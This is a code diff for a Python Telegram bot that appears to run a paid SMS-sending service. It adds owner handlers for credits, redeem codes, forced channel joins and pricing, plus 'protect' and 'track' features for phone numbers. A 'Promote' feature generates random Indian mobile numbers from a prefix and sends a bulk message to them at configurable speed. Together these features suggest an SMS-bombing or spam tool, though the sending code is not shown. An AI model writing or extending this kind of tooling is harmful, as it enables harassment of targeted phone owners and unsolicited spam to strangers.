+        "name":fsmd.get("plan_name","Plan"),"price":fsmd.get("plan_price",0),
+        "credits":fsmd.get("plan_credits",0),"link":link})
+    save(d); await state.clear()
+    await msg.answer(f"✅ Added!", reply_markup=kb([(sc("back"), "owner:pricing:menu")]), parse_mode="HTML")
+
+@R.callback_query(F.data.startswith("owner:pricing:del:"))
+async def pricing_del(cq, state):
+    d = load()
+    if not is_owner(cq.from_user.id, d): await cq.answer("🚫 Owner!", show_alert=True); return
+    idx = int(cq.data.split(":")[-1]); plans = d.get("pricing", {}).get("plans", [])
+    if 0 <= idx < len(plans): plans.pop(idx); save(d); await cq.answer("🗑")
+    await pricing_menu(cq, state)
+
+# ============ REDEEM ============
+@R.callback_query(F.data == "owner:redeem:menu")
+async def redeem_menu(cq, state):
+    d = load()
+    if not is_owner(cq.from_user.id, d): await cq.answer("🚫 Owner!", show_alert=True); return
+    codes = d.get("redeem_codes", {})
+    lines = [f"{em(EMOJI_GIFT,'🎁')} <b>Redeem</b>\n\nTotal: <b>{len(codes)}</b>\n"]
+    for code, info in list(codes.items())[:10]:
+        lines.append(f"• <code>{code}</code> — {info.get('credits',0)} cr × {info.get('uses_left',0)}")
+    rows = [[btn("ɢᴇɴ ᴄᴏᴅᴇ","owner:redeem:gen",EMOJI_CHECK,"➕")],
+            [btn("ʙᴀᴄᴋ","owner:home",EMOJI_GEAR,"🔙")]]
+    try: await cq.message.edit_text("\n".join(lines), reply_markup=InlineKeyboardMarkup(inline_keyboard=rows), parse_mode="HTML")
+    except: pass
+
+@R.callback_query(F.data == "owner:redeem:gen")
+async def redeem_gen(cq, state):
+    await state.set_state(S.gen_redeem_credits)
+    await cq.message.edit_text(f"🎁 <b>1/2</b>\n\nCredits per use:", reply_markup=kb([(sc("cancel"), "owner:redeem:menu")]), parse_mode="HTML")
+
+@R.message(S.gen_redeem_credits)
+async def r_credits(msg, state):
+    try: c = int(msg.text.strip())
+    except: await msg.answer("❌ Number:"); return
+    await state.update_data(redeem_credits=c); await state.set_state(S.gen_redeem_uses)
+    await msg.answer(f"🎁 <b>2/2</b>\n\nMax uses:")
+
+@R.message(S.gen_redeem_uses)
+async def r_uses(msg, state):
+    try: u = int(msg.text.strip())
+    except: await msg.answer("❌ Number:"); return
+    fsmd = await state.get_data(); credits = fsmd.get("redeem_credits", 1)
+    code = "GIFT" + "".join(random.choices(string.ascii_uppercase + string.digits, k=8))
+    d = load()
+    d.setdefault("redeem_codes", {})[code] = {"credits":credits,"uses_left":u,"total_uses":u,
+        "created_by":msg.from_user.id,"created_at":int(time.time())}
+    save(d); await state.clear()
+    await msg.answer(f"{em(EMOJI_GIFT,'🎁')} <b>Code Generated!</b>\n\n<code>{code}</code>\n💰 {credits} cr × {u} uses",
+        reply_markup=kb([(sc("back"), "owner:redeem:menu")]), parse_mode="HTML")
+
+# ============ CREDITS ADD/DEDUCT ============
+@R.callback_query(F.data == "owner:credits:add")
+async def credits_add(cq, state):
+    d = load()
+    if not is_owner(cq.from_user.id, d): await cq.answer("🚫 Owner!", show_alert=True); return
+    await state.set_state(S.add_credits_uid)
+    await cq.message.edit_text(f"{em(EMOJI_MONEY,'💰')} <b>Add Credits 1/2</b>\n\nUser ID:",
+        reply_markup=kb([(sc("cancel"), "owner:home")]), parse_mode="HTML")
+
+@R.message(S.add_credits_uid)
+async def ca_uid(msg, state):
+    d = load()
+    if not is_owner(msg.from_user.id, d): await state.clear(); return
+    try: t = int(msg.text.strip())
+    except: await msg.answer(f"{em(EMOJI_CROSS,'❌')} Valid ID"); return
+    if str(t) not in d.get("users", {}): await msg.answer(f"{em(EMOJI_CROSS,'❌')} Not found"); return
+    await state.update_data(target_uid=t); await state.set_state(S.add_credits_amount)
+    await msg.answer(f"{em(EMOJI_MONEY,'💰')} <b>2/2</b>\n\nUser: <code>{t}</code>\nCurrent: <b>{get_credits(t, d)}</b>\n\nAmount?")
+
+@R.message(S.add_credits_amount)
+async def ca_amt(msg, state):
+    d = load()
+    if not is_owner(msg.from_user.id, d): await state.clear(); return
+    try:
+        amt = int(msg.text.strip())
+        if amt <= 0: raise ValueError
+    except: await msg.answer(f"{em(EMOJI_CROSS,'❌')} Positive number"); return
+    fsmd = await state.get_data(); t = fsmd.get("target_uid")
+    add_credits(t, amt, d); save(d); await state.clear()
+    await msg.answer(f"{em(EMOJI_CHECK,'✅')} Added!\nUser: <code>{t}</code>\n+{amt}\nNew: <b>{get_credits(t, d)}</b>",
+        reply_markup=kb([(sc("back"), "owner:home")]), parse_mode="HTML")
+    try: await msg.bot.send_message(t, f"{em(EMOJI_GIFT,'🎉')} +{amt} credits!\nBalance: {get_credits(t, d)}", parse_mode="HTML")
+    except: pass
+
+@R.callback_query(F.data == "owner:credits:deduct")
+async def credits_ded(cq, state):
+    d = load()
+    if not is_owner(cq.from_user.id, d): await cq.answer("🚫 Owner!", show_alert=True); return
+    await state.set_state(S.deduct_credits_uid)
+    await cq.message.edit_text(f"{em(EMOJI_MONEY,'💰')} <b>Deduct 1/2</b>\n\nUser ID:",
+        reply_markup=kb([(sc("cancel"), "owner:home")]), parse_mode="HTML")
+
+@R.message(S.deduct_credits_uid)
+async def cd_uid(msg, state):
+    d = load()
+    if not is_owner(msg.from_user.id, d): await state.clear(); return
+    try: t = int(msg.text.strip())
+    except: await msg.answer(f"{em(EMOJI_CROSS,'❌')} Valid ID"); return
+    if str(t) not in d.get("users", {}): await msg.answer(f"{em(EMOJI_CROSS,'❌')} Not found"); return
+    await state.update_data(target_uid=t); await state.set_state(S.deduct_credits_amount)
+    await msg.answer(f"{em(EMOJI_MONEY,'💰')} <b>2/2</b>\n\nUser: <code>{t}</code>\nCurrent: <b>{get_credits(t, d)}</b>\n\nDeduct?")
+
+@R.message(S.deduct_credits_amount)
+async def cd_amt(msg, state):
+    d = load()
+    if not is_owner(msg.from_user.id, d): await state.clear(); return
+    try:
+        amt = int(msg.text.strip())
+        if amt <= 0: raise ValueError
+    except: await msg.answer(f"{em(EMOJI_CROSS,'❌')} Positive number"); return
+    fsmd = await state.get_data(); t = fsmd.get("target_uid")
+    cur = get_credits(t, d); actual = min(amt, cur)
+    if actual <= 0: await msg.answer(f"{em(EMOJI_CROSS,'❌')} No credits"); await state.clear(); return
+    deduct_credits(t, actual, d); save(d); await state.clear()
+    await msg.answer(f"{em(EMOJI_CHECK,'✅')} Deducted!\n-{actual}\nNew: <b>{get_credits(t, d)}</b>",
+        reply_markup=kb([(sc("back"), "owner:home")]), parse_mode="HTML")
+
+# ============ ADD/DEDUCT ALL ============
+@R.callback_query(F.data == "owner:add_all_credits")
+async def add_all(cq, state):
+    d = load()
+    if not is_owner(cq.from_user.id, d): await cq.answer("🚫 Owner!", show_alert=True); return
+    await state.set_state(S.add_all_credits_amount)
+    await cq.message.edit_text(f"{em(EMOJI_MONEY,'💰')} <b>Add ALL</b>\n\nCredits per user:", reply_markup=kb([(sc("cancel"), "owner:home")]), parse_mode="HTML")
+
+@R.message(S.add_all_credits_amount)
+async def add_all_done(msg, state):
+    d = load()
+    if not is_owner(msg.from_user.id, d): await state.clear(); return
+    try:
+        amt = int(msg.text.strip())
+        if amt <= 0: raise ValueError
+    except: await msg.answer(f"{em(EMOJI_CROSS,'❌')} Positive"); return
+    await state.clear()
+    users = d.get("users", {})
+    if not users: await msg.answer(f"{em(EMOJI_CROSS,'❌')} No users"); return
+    for uid_str in users: add_credits(int(uid_str), amt, d)
+    save(d)
+    ok = 0
+    for uid_str in users:
+        try: await msg.bot.send_message(int(uid_str), f"{em(EMOJI_GIFT,'🎉')} +{amt} credits!", parse_mode="HTML"); ok += 1; await asyncio.sleep(0.05)
+        except: pass
+    await msg.answer(f"{em(EMOJI_CHECK,'✅')} Added {amt} to {len(users)} users. Notified: {ok}",
+        reply_markup=kb([(sc("back"), "owner:home")]), parse_mode="HTML")
+
+@R.callback_query(F.data == "owner:deduct_all_credits")
+async def ded_all(cq, state):
+    d = load()
+    if not is_owner(cq.from_user.id, d): await cq.answer("🚫 Owner!", show_alert=True); return
+    await state.set_state(S.deduct_all_credits_amount)
+    await cq.message.edit_text(f"{em(EMOJI_MONEY,'💰')} <b>Deduct ALL</b>\n\nCredits per user:", reply_markup=kb([(sc("cancel"), "owner:home")]), parse_mode="HTML")
+
+@R.message(S.deduct_all_credits_amount)
+async def ded_all_done(msg, state):
+    d = load()
+    if not is_owner(msg.from_user.id, d): await state.clear(); return
+    try:
+        amt = int(msg.text.strip())
+        if amt <= 0: raise ValueError
+    except: await msg.answer(f"{em(EMOJI_CROSS,'❌')} Positive"); return
+    await state.clear()
+    users = d.get("users", {}); owners = d.get("owners", [MAIN_OWNER]); admins = d.get("admins", [])
+    n = 0; total = 0
+    for uid_str, ud in users.items():
+        uid = int(uid_str)
+        if uid in owners or uid in admins: continue
+        cur = ud.get("credits", 0)
+        if cur > 0:
+            actual = min(amt, cur)
+            ud["credits"] = cur - actual; n += 1; total += actual
+    save(d)
+    await msg.answer(f"{em(EMOJI_CHECK,'✅')} Deducted {total} from {n} users",
+        reply_markup=kb([(sc("back"), "owner:home")]), parse_mode="HTML")
+
+# ============ FORCE JOIN ============
+@R.callback_query(F.data == "owner:fj:menu")
+async def fj_menu(cq, state):
+    d = load()
+    if not is_owner(cq.from_user.id, d): await cq.answer("🚫 Owner!", show_alert=True); return
+    fj = d.get("force_join", {})
+    st = "🟢 ON" if fj.get("enabled") else "🔴 OFF"
+    lines = [f"{em(EMOJI_BELL,'📢')} <b>Force Join</b>\n\nStatus: {st}\n"]
+    for ch in fj.get("channels", []): lines.append(f"• {ch.get('title','Ch')} — <code>{ch.get('id')}</code>")
+    rows = [[btn("ᴛᴏɢɢʟᴇ","owner:fj:toggle",EMOJI_GEAR,"🔁")],
+            [btn("ᴀᴅᴅ ᴄʜᴀɴɴᴇʟ","owner:fj:add",EMOJI_CHECK,"➕")],
+            [btn("ʙᴀᴄᴋ","owner:home",EMOJI_GEAR,"🔙")]]
+    try: await cq.message.edit_text("\n".join(lines), reply_markup=InlineKeyboardMarkup(inline_keyboard=rows), parse_mode="HTML")
+    except: pass
+
+@R.callback_query(F.data == "owner:fj:toggle")
+async def fj_toggle(cq, state):
+    d = load()
+    if not is_owner(cq.from_user.id, d): await cq.answer("🚫 Owner!", show_alert=True); return
+    fj = d.setdefault("force_join", {"enabled":False,"channels":[]})
+    fj["enabled"] = not fj.get("enabled", False); save(d)
+    await cq.answer(f"{'✅ Enabled' if fj['enabled'] else '❌ Disabled'}")
+    await fj_menu(cq, state)
+
+@R.callback_query(F.data == "owner:fj:add")
+async def fj_add(cq, state):
+    await state.set_state(S.fj_add_channel)
+    await cq.message.edit_text(f"{em(EMOJI_BELL,'📢')} <b>Add Channel 1/2</b>\n\nChannel ID (-100...):",
+        reply_markup=kb([(sc("cancel"), "owner:fj:menu")]), parse_mode="HTML")
+
+@R.message(S.fj_add_channel)
+async def fj_ch(msg, state):
+    try: ch = int(msg.text.strip())
+    except: await msg.answer(f"{em(EMOJI_CROSS,'❌')} Valid ID"); return
+    await state.update_data(fj_ch=ch); await state.set_state(S.fj_add_link)
+    await msg.answer(f"{em(EMOJI_BELL,'📢')} <b>2/2</b>\n\nLink (t.me/...):")
+
+@R.message(S.fj_add_link)
+async def fj_lnk(msg, state):
+    link = msg.text.strip(); fsmd = await state.get_data(); d = load()
+    d.setdefault("force_join", {"enabled":False,"channels":[]})
+    d["force_join"].setdefault("channels", []).append({"id":fsmd.get("fj_ch"),"title":f"Ch {len(d['force_join']['channels'])+1}",
+        "link":link,"required":True})
+    save(d); await state.clear()
+    await msg.answer(f"{em(EMOJI_CHECK,'✅')} Added!", reply_markup=kb([(sc("back"), "owner:fj:menu")]), parse_mode="HTML")
+
+# ============ SETTINGS / SMS HISTORY / PROTECT / TRACK / TRANSFER / INFO / REDEEM / REFER ============
+@R.callback_query(F.data == "owner:settings")
+async def settings(cq, state):
+    d = load()
+    if not is_owner(cq.from_user.id, d): await cq.answer("🚫 Owner!", show_alert=True); return
+    s = d.get("settings", {})
+    try: await cq.message.edit_text(
+        f"{em(EMOJI_GEAR,'⚙️')} <b>Settings</b>\n\n• Ref credits: <b>{s.get('ref_credits',3)}</b>\n• Max owners: <b>{s.get('max_owners',6)}</b>",
+        reply_markup=kb([(sc("back"), "owner:home")]), parse_mode="HTML")
+    except: pass
+
+@R.callback_query(F.data == "owner:sms_history")
+async def sms_hist(cq, state):
+    d = load()
+    if not is_owner(cq.from_user.id, d): await cq.answer("🚫 Owner!", show_alert=True); return
+    hist = d.get("sms_history", {}); total = sum(len(v) for v in hist.values())
+    lines = [f"{em(EMOJI_STAR,'📋')} <b>SMS History</b>\n\nTotal: <b>{total}</b>\n"]
+    for uid_str, entries in list(hist.items())[:5]:
+        if entries:
+            last = entries[-1]
+            lines.append(f"• <code>{uid_str}</code>: {len(entries)} (last: {fmt_time(last.get('timestamp',0))})")
+    try: await cq.message.edit_text("\n".join(lines), reply_markup=kb([(sc("back"), "owner:home")]), parse_mode="HTML")
+    except: pass
+
+@R.callback_query(F.data == "owner:protect")
+async def protect_start(cq, state):
+    d = load()
+    if not is_owner(cq.from_user.id, d): await cq.answer("🚫 Owner!", show_alert=True); return
+    await state.set_state(S.protect_number)
+    await cq.message.edit_text(f"{em(EMOJI_LOCK,'🔒')} <b>Protect Number</b>\n\nNumber:", reply_markup=kb([(sc("cancel"), "owner:home")]), parse_mode="HTML")
+
+@R.message(S.protect_number)
+async def protect_done(msg, state):
+    d = load()
+    if not is_owner(msg.from_user.id, d): await state.clear(); return
+    n = msg.text.strip()
+    if not n.replace("+","").replace(" ","").isdigit() or len(n) < 7:
+        await msg.answer(f"{em(EMOJI_CROSS,'❌')} Invalid"); return
+    PROTECTED_NUMBERS[n] = msg.from_user.id; d["protected_numbers"] = PROTECTED_NUMBERS; save(d); await state.clear()
+    await msg.answer(f"{em(EMOJI_LOCK,'🔒')} Protected: <code>{n}</code>", reply_markup=kb([(sc("back"), "owner:home")]), parse_mode="HTML")
+
+@R.callback_query(F.data == "owner:protected_list")
+async def protected_list(cq, state):
+    d = load(); uid = cq.from_user.id
+    if not is_admin(uid, d): await cq.answer("🚫", show_alert=True); return
+    protected = d.get("protected_numbers", {})
+    if not protected:
+        try: await cq.message.edit_text(f"{em(EMOJI_LOCK,'🔐')} <b>Protected</b>\n\n❌ None",
+            reply_markup=kb([(sc("back"), "owner:home")]), parse_mode="HTML")
+        except: pass
+        return
+    lines = [f"{em(EMOJI_LOCK,'🔐')} <b>Protected</b>\n"]
+    io = is_owner(uid, d) or is_main_owner(uid)
+    for n, p in protected.items():
+        disp = n if io else mask_num(n)
+        lines.append(f"📞 <code>{disp}</code> — by <code>{p}</code>")
+    rows = []
+    if io: rows.append([btn("ʀᴇᴍᴏᴠᴇ","owner:protected_remove",EMOJI_CROSS,"🗑")])
+    rows.append([btn("ʙᴀᴄᴋ","owner:home",EMOJI_GEAR,"🔙")])
+    try: await cq.message.edit_text("\n".join(lines), reply_markup=InlineKeyboardMarkup(inline_keyboard=rows), parse_mode="HTML")
+    except: pass
+
+@R.callback_query(F.data == "owner:protected_remove")
+async def protected_remove(cq, state):
+    d = load()
+    if not is_owner(cq.from_user.id, d): await cq.answer("🚫", show_alert=True); return
+    protected = d.get("protected_numbers", {})
+    rows = [[btn(n, f"owner:protected_del:{n}", EMOJI_CROSS, "🗑")] for n in protected]
+    rows.append([btn("ʙᴀᴄᴋ","owner:protected_list",EMOJI_GEAR,"🔙")])
+    try: await cq.message.edit_text(f"🗑 <b>Remove Protection</b>", reply_markup=InlineKeyboardMarkup(inline_keyboard=rows), parse_mode="HTML")
+    except: pass
+
+@R.callback_query(F.data.startswith("owner:protected_del:"))
+async def protected_del(cq, state):
+    d = load()
+    if not is_owner(cq.from_user.id, d): await cq.answer("🚫", show_alert=True); return
+    n = cq.data.split("owner:protected_del:", 1)[1]
+    if n in d.get("protected_numbers", {}):
+        del d["protected_numbers"][n]; save(d)
+        global PROTECTED_NUMBERS
+        PROTECTED_NUMBERS = d["protected_numbers"]
+        await cq.answer(f"✅ Removed", show_alert=True)
+    await protected_list(cq, state)
+
+@R.callback_query(F.data == "owner:track")
+async def track_start(cq, state):
+    d = load()
+    if not is_owner(cq.from_user.id, d): await cq.answer("🚫", show_alert=True); return
+    await state.set_state(S.track_number)
+    await cq.message.edit_text(f"{em(EMOJI_STAR,'📊')} <b>Track Number</b>\n\nNumber:", reply_markup=kb([(sc("cancel"), "owner:home")]), parse_mode="HTML")
+
+@R.message(S.track_number)
+async def track_done(msg, state):
+    d = load()
+    if not is_owner(msg.from_user.id, d): await state.clear(); return
+    n = msg.text.strip()
+    if not n.replace("+","").replace(" ","").isdigit() or len(n) < 7:
+        await msg.answer(f"{em(EMOJI_CROSS,'❌')} Invalid"); return
+    await state.clear()
+    hist = d.get("sms_history", {}); senders = []
+    for uid_str, hl in hist.items():
+        for e in hl:
+            if e.get("number") == n:
+                ud = d.get("users", {}).get(uid_str, {})
+                senders.append({"uid":int(uid_str),"name":ud.get("name","?"),"ts":e.get("timestamp",0)})
+                break
+    if not senders:
+        await msg.answer(f"{em(EMOJI_CROSS,'❌')} No records for {n}", reply_markup=kb([(sc("back"), "owner:home")]), parse_mode="HTML"); return
+    lines = [f"📞 <code>{n}</code>\n"]
+    for s in senders: lines.append(f"• <code>{s['uid']}</code> — {s['name'][:20]} — {fmt_time(s['ts'])}")
+    await msg.answer("\n".join(lines), reply_markup=kb([(sc("back"), "owner:home")]), parse_mode="HTML")
+
+@R.callback_query(F.data == "user:transfer")
+async def transfer_start(cq, state):
+    d = load(); uid = cq.from_user.id
+    if is_banned(uid, d): await cq.answer("🚫 Banned!", show_alert=True); return
+    if not can_use(uid, d): await cq.answer("⛔ No access!", show_alert=True); return
+    cur = get_credits(uid, d)
+    if cur < 2: await cq.answer("❌ Min 2 credits!", show_alert=True); return
+    await state.set_state(S.transfer_credits_uid)
+    await cq.message.edit_text(f"{em(EMOJI_MONEY,'💸')} <b>Transfer</b>\n\n💰 Your: <b>{cur}</b>\n⚠️ Half only!\n\n<b>1/2</b> — Target User ID:",
+        reply_markup=kb([(sc("cancel"), "user:home")]), parse_mode="HTML")
+
+@R.message(S.transfer_credits_uid)
+async def t_uid(msg, state):
+    d = load(); uid = msg.from_user.id
+    try: t = int(msg.text.strip())
+    except: await msg.answer(f"{em(EMOJI_CROSS,'❌')} Valid ID"); return
+    if t == uid: await msg.answer(f"{em(EMOJI_CROSS,'❌')} Self!"); return
+    if str(t) not in d.get("users", {}): await msg.answer(f"{em(EMOJI_CROSS,'❌')} Not found"); return
+    cur = get_credits(uid, d)
+    if cur < 2: await msg.answer(f"{em(EMOJI_CROSS,'❌')} Min 2!"); return
+    await state.update_data(target_uid=t); await state.set_state(S.transfer_credits_amount)
+    half = cur // 2
+    await msg.answer(f"{em(EMOJI_MONEY,'💸')} <b>2/2</b>\n\nTarget: <code>{t}</code>\nYour: <b>{cur}</b>\nMax (half): <b>{half}</b>\n\nAmount?")
+
+@R.message(S.transfer_credits_amount)
+async def t_amt(msg, state):
+    d = load(); uid = msg.from_user.id
+    try:
+        amt = int(msg.text.strip())
+        if amt <= 0: raise ValueError
+    except: await msg.answer(f"{em(EMOJI_CROSS,'❌')} Positive"); return
+    fsmd = await state.get_data(); t = fsmd.get("target_uid")
+    cur = get_credits(uid, d); mx = cur // 2
+    if amt > mx: await msg.answer(f"{em(EMOJI_CROSS,'❌')} Max {mx}!"); return
+    if not deduct_credits(uid, amt, d): await msg.answer(f"{em(EMOJI_CROSS,'❌')} Fail"); return
+    add_credits(t, amt, d); save(d); await state.clear()
+    try: await msg.bot.send_message(t, f"{em(EMOJI_MONEY,'💸')} +{amt} credits from <code>{uid}</code>", parse_mode="HTML")
+    except: pass
+    await msg.answer(f"{em(EMOJI_CHECK,'✅')} Sent!\n<code>{t}</code>\n+{amt}\nYour: <b>{get_credits(uid, d)}</b>",
+        reply_markup=kb([(sc("home"), "user:home")]), parse_mode="HTML")
+
+@R.callback_query(F.data == "user:info")
+async def user_info(cq, state):
+    try: await cq.message.edit_text(
+        f"{em(EMOJI_GEAR,'ℹ️')} <b>Bot Info</b>\n\nVersion: <b>{_VERSION}</b>\nOwner: <b>{SUPER_ADMIN_NAME}</b>\n🔗 {SUPER_ADMIN_LINK}\n\n⚠️ Scanning only on Refresh.",
+        reply_markup=kb([(sc("back"), "user:home")]), parse_mode="HTML")
+    except: pass
+
+@R.callback_query(F.data == "user:redeem")
+async def user_redeem(cq, state):
+    d = load()
+    if is_banned(cq.from_user.id, d): await cq.answer("🚫", show_alert=True); return
+    await state.set_state(S.redeem_code)
+    await cq.message.edit_text(f"{em(EMOJI_GIFT,'🎁')} <b>Redeem Code</b>\n\nCode:", reply_markup=kb([(sc("cancel"), "user:home")]), parse_mode="HTML")
+
+@R.message(S.redeem_code)
+async def user_redeem_done(msg, state):
+    code = msg.text.strip().upper(); d = load(); codes = d.get("redeem_codes", {})
+    if code not in codes: await msg.answer(f"{em(EMOJI_CROSS,'❌')} Invalid"); return
+    info = codes[code]
+    if info.get("uses_left", 0) <= 0: await msg.answer(f"{em(EMOJI_CROSS,'❌')} Expired"); return
+    add_credits(msg.from_user.id, info["credits"], d)
+    info["uses_left"] -= 1
+    if info["uses_left"] <= 0: del codes[code]
+    save(d); await state.clear()
+    await msg.answer(f"{em(EMOJI_GIFT,'🎉')} +{info['credits']} credits!\nBalance: <b>{get_credits(msg.from_user.id, d)}</b>",
+        reply_markup=kb([(sc("home"), "user:home")]), parse_mode="HTML")
+
+@R.callback_query(F.data == "user:refer")
+async def user_refer(cq, state):
+    d = load(); uid = cq.from_user.id
+    code = gen_ref_code(uid, d); save(d)
+    try:
+        bi = await cq.bot.get_me(); link = f"https://t.me/{bi.username}?start={code}"
+    except: link = f"start={code}"
+    try: await cq.message.edit_text(
+        f"{em(EMOJI_STAR,'👥')} <b>Refer & Earn</b>\n\n🎁 Code: <code>{code}</code>\n🔗 Link:\n<code>{link}</code>\n\n💰 +{d.get('settings',{}).get('ref_credits',3)} credits per referral!",
+        reply_markup=kb([(sc("back"), "user:home")]), parse_mode="HTML")
+    except: pass
+
+@R.callback_query(F.data == "user:credits")
+async def user_credits(cq, state):
+    d = load(); ud = d["users"].get(str(cq.from_user.id), {})
+    try: await cq.message.edit_text(f"{em(EMOJI_MONEY,'💰')} <b>Credits</b>\n\n💳 Balance: <b>{ud.get('credits',0)}</b>\n🔢 Uses: <b>{ud.get('uses',0)}</b>",
+        reply_markup=kb([(sc("back"), "user:home")]), parse_mode="HTML")
+    except: pass
+
+@R.callback_query(F.data == "user:stats")
+async def user_stats(cq, state):
+    d = load(); ud = d["users"].get(str(cq.from_user.id), {})
+    try: await cq.message.edit_text(f"{em(EMOJI_STAR,'📊')} <b>Stats</b>\n\n💰 {ud.get('credits',0)}\n🔢 {ud.get('uses',0)}\n📞 {fmt_time(ud.get('joined_at',0))}",
+        reply_markup=kb([(sc("back"), "user:home")]), parse_mode="HTML")
+    except: pass
+
+@R.callback_query(F.data == "user:sms_history")
+async def user_sms_hist(cq, state):
+    d = load(); hl = d.get("sms_history", {}).get(str(cq.from_user.id), [])
+    if not hl:
+        try: await cq.message.edit_text(f"{em(EMOJI_STAR,'📜')} <b>SMS History</b>\n\n❌ None",
+            reply_markup=kb([(sc("back"), "user:home")]), parse_mode="HTML")
+        except: pass
+        return
+    lines = [f"{em(EMOJI_STAR,'📜')} <b>Last 10</b>\n"]
+    for h in hl[-10:]: lines.append(f"• <code>{h.get('number','?')}</code> — {h.get('status','?')} — {fmt_time(h.get('timestamp',0))}")
+    try: await cq.message.edit_text("\n".join(lines), reply_markup=kb([(sc("back"), "user:home")]), parse_mode="HTML")
+    except: pass
+
+@R.callback_query(F.data == "user:pricing")
+async def user_pricing(cq, state):
+    d = load(); plans = d.get("pricing", {}).get("plans", [])
+    if not plans:
+        try: await cq.message.edit_text(f"{em(EMOJI_MONEY,'💰')} <b>Plans</b>\n\n❌ None",
+            reply_markup=kb([(sc("back"), "user:home")]), parse_mode="HTML")
+        except: pass
+        return
+    lines = [f"{em(EMOJI_MONEY,'💰')} <b>Pricing</b>\n"]
+    rows = []
+    for i, p in enumerate(plans, 1):
+        lines.append(f"{i}. <b>{p.get('name','?')}</b> — {p.get('credits',0)} cr — ₹{p.get('price',0)}")
+        if p.get("link"): rows.append([btn_url(f"ʙᴜʏ {p.get('name','')[:15]}", p["link"], EMOJI_MONEY, "💰")])
+    rows.append([btn("ʙᴀᴄᴋ","user:home",EMOJI_GEAR,"🔙")])
+    try: await cq.message.edit_text("\n".join(lines), reply_markup=InlineKeyboardMarkup(inline_keyboard=rows), parse_mode="HTML")
+    except: pass
+
+@R.callback_query(F.data.in_({"user:home","user:cancel"}))
+async def user_home(cq, state):
+    await state.clear(); d = load()
+    try: await cq.message.edit_text(user_text(cq.from_user.id, d), reply_markup=user_kb(), parse_mode="HTML")
+    except: pass
+
+# ============ PROMOTE ============
+@R.callback_query(F.data == "admin:promote:menu")
+async def promote_menu(cq, state):
+    await state.clear(); d = load()
+    if not is_admin(cq.from_user.id, d): await cq.answer("🚫 Admin!", show_alert=True); return
+    try: await cq.message.edit_text(promote_text(d), reply_markup=promote_kb(), parse_mode="HTML")
+    except: pass
+
+@R.callback_query(F.data == "admin:promote:demo")
+async def p_demo(cq, state):
+    d = load()
+    if not is_admin(cq.from_user.id, d): await cq.answer("🚫", show_alert=True); return
+    await state.set_state(S.promote_demo)
+    await cq.message.edit_text(f"{em(EMOJI_PHONE,'📞')} <b>Demo Number</b>\n\nTest SMS yahan jayega:\n<i>9876543210</i>",
+        reply_markup=kb([(sc("cancel"), "admin:promote:menu")]), parse_mode="HTML")
+
+@R.message(S.promote_demo)
+async def p_demo_done(msg, state):
+    d = load()
+    if not is_admin(msg.from_user.id, d): await state.clear(); return
+    raw = msg.text.strip().replace("+91","").replace("+","").replace(" ","").replace("-","")
+    if not raw.isdigit() or len(raw) != 10 or raw[0] not in "6789":
+        await msg.answer(f"{em(EMOJI_CROSS,'❌')} 10 digits, first 6-9"); return
+    d.setdefault("promote", {})["demo_number"] = raw; save(d); await state.clear()
+    await msg.answer(f"{em(EMOJI_CHECK,'✅')} Demo: <code>{raw}</code>", reply_markup=promote_kb(), parse_mode="HTML")
+
+@R.callback_query(F.data == "admin:promote:msg")
+async def p_msg(cq, state):
+    d = load()
+    if not is_admin(cq.from_user.id, d): await cq.answer("🚫", show_alert=True); return
+    await state.set_state(S.promote_msg)
+    await cq.message.edit_text(f"{em(EMOJI_STAR,'💬')} <b>Message</b>\n\nType karo (multi-line OK):",
+        reply_markup=kb([(sc("cancel"), "admin:promote:menu")]), parse_mode="HTML")
+
+@R.message(S.promote_msg)
+async def p_msg_done(msg, state):
+    d = load()
+    if not is_admin(msg.from_user.id, d): await state.clear(); return
+    text = (msg.text or "").strip()
+    if not text: await msg.answer(f"{em(EMOJI_CROSS,'❌')} Empty"); return
+    d.setdefault("promote", {})["message"] = text; save(d); await state.clear()
+    await msg.answer(f"{em(EMOJI_CHECK,'✅')} Saved ({len(text)} chars)", reply_markup=promote_kb(), parse_mode="HTML")
+
+@R.callback_query(F.data == "admin:promote:example")
+async def p_ex(cq, state):
+    d = load()
+    if not is_admin(cq.from_user.id, d): await cq.answer("🚫", show_alert=True); return
+    await state.set_state(S.promote_prefix)
+    await cq.message.edit_text(f"{em(EMOJI_PHONE,'🔢')} <b>Example Prefix</b>\n\n1-10 digits (6-9 start):\n<i>600175 → random suffix</i>",
+        reply_markup=kb([(sc("cancel"), "admin:promote:menu")]), parse_mode="HTML")
+
+@R.message(S.promote_prefix)
+async def p_ex_done(msg, state):
+    d = load()
+    if not is_admin(msg.from_user.id, d): await state.clear(); return
+    p = msg.text.strip().replace("+91","").replace("+","").replace(" ","").replace("-","")
+    if not p.isdigit() or not (1 <= len(p) <= 10):
+        await msg.answer(f"{em(EMOJI_CROSS,'❌')} 1-10 digits"); return
+    if p[0] not in "6789": await msg.answer(f"{em(EMOJI_CROSS,'❌')} First 6-9"); return
+    sample = gen_promote_num(p)
+    d.setdefault("promote", {})["example_prefix"] = p; save(d); await state.clear()
+    await msg.answer(f"{em(EMOJI_CHECK,'✅')} Prefix: <code>{p}</code>\nSample: <code>{sample}</code>",
+        reply_markup=promote_kb(), parse_mode="HTML")
+
+@R.callback_query(F.data == "admin:promote:amount")
+async def p_amt(cq, state):
+    d = load()
+    if not is_admin(cq.from_user.id, d): await cq.answer("🚫", show_alert=True); return
+    await state.set_state(S.promote_amount)
+    await cq.message.edit_text(f"{em(EMOJI_STAR,'🔢')} <b>Amount</b>\n\nMax {_PROMOTE_MAX}:",
+        reply_markup=kb([(sc("cancel"), "admin:promote:menu")]), parse_mode="HTML")
+
+@R.message(S.promote_amount)
+async def p_amt_done(msg, state):
+    d = load()
+    if not is_admin(msg.from_user.id, d): await state.clear(); return
+    try:
+        a = int(msg.text.strip())
+        if a < 1 or a > _PROMOTE_MAX: raise ValueError
+    except: await msg.answer(f"{em(EMOJI_CROSS,'❌')} 1-{_PROMOTE_MAX}"); return
+    d.setdefault("promote", {})["amount"] = a; save(d); await state.clear()
+    await msg.answer(f"{em(EMOJI_CHECK,'✅')} Amount: <b>{a}</b>", reply_markup=promote_kb(), parse_mode="HTML")
+
+@R.callback_query(F.data == "admin:promote:speed")
+async def p_speed(cq, state):
+    d = load()
+    if not is_admin(cq.from_user.id, d): await cq.answer("🚫", show_alert=True); return
+    p = d.get("promote", {}); cur = p.get("speed", SPEED_MEDIUM); amt = p.get("amount", 0)
+    def est(sp, a):
+        if a <= 0: return "—"
+        sec = a * (sp + 0.3)
